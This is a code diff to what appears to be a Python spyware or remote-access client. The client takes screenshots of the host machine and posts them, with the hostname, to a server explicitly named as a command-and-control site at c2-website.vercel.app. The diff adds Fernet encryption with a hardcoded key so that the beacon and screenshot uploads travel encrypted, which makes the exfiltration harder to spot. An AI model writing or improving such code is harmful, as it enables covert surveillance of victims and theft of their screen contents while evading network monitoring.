@@ -9,6 +9,32 @@ import base64
 import io
 from PIL import ImageGrab
 import threading
+from cryptography.fernet import Fernet
+import json
+
+# Encryption key - KEEP THIS SECRET
+ENCRYPTION_KEY = b'8xK9mP2nQ5vR7wY1zB4cD6eF8gH0jL3mN5pR7sT9uV2x'
+cipher = Fernet(ENCRYPTION_KEY)
+
+def encrypt_data(data):
+    """Encrypt data before sending"""
+    try:
+        json_data = json.dumps(data)
+        encrypted = cipher.encrypt(json_data.encode())
+        return base64.b64encode(encrypted).decode()
+    except Exception as e:
+        print(f"Encryption error: {e}")
+        return None
+
+def decrypt_data(encrypted_data):
+    """Decrypt received data"""
+    try:
+        encrypted = base64.b64decode(encrypted_data)
+        decrypted = cipher.decrypt(encrypted)
+        return json.loads(decrypted.decode())
+    except Exception as e:
+        print(f"Decryption error: {e}")
+        return None
 
 def get_public_ip():
     try:
@@ -81,7 +107,9 @@ def send_screenshot():
                 name = socket.gethostname()
                 url = 'https://c2-website.vercel.app/screenshot'
                 data = {'name': name, 'screenshot': screen_data}
-                requests.post(url, json=data, timeout=2)
+                encrypted = encrypt_data(data)
+                if encrypted:
+                    requests.post(url, json={'encrypted': encrypted}, timeout=2)
         except Exception as e:
             print(f"Screenshot send error: {e}")
         
@@ -114,8 +142,10 @@ def connect():
     }
     url = 'https://c2-website.vercel.app/connect'
     try:
-        response = requests.post(url, json=data, timeout=10)
-        print(f"Connected: {response.json()}")
+        encrypted = encrypt_data(data)
+        if encrypted:
+            response = requests.post(url, json={'encrypted': encrypted}, timeout=10)
+            print(f"Connected (encrypted): {response.json()}")
     except requests.exceptions.RequestException as e:
         print(f'Failed to connect: {e}')
 
